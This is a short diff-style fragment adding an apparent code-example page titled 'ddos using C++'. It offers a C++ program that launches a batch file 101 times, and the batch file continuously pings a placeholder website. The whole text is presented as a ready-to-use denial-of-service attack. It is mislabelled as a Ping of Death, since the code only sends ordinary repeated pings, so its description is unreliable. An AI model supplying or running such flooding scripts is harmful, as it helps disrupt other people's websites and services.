@@ -1,0 +1,2 @@
+__code-examples__cpp__ddos_using_C%2B%2B__?
+/* 	Program to perform Ping Of Death (POD) attack using C++ */ #include &lt;bits/stdc++.h&gt; using namespace std; int main (void) {     int i, j;     for (i = 0; i &lt;= 100; i++) {         system(&quot;start ddos.bat&quot;);     }     return 0; }  Make a file called ddos.bat and place both .cpp and .bat file in same folder  @echo off color 0a ping www.yourwebsitehere.com -t
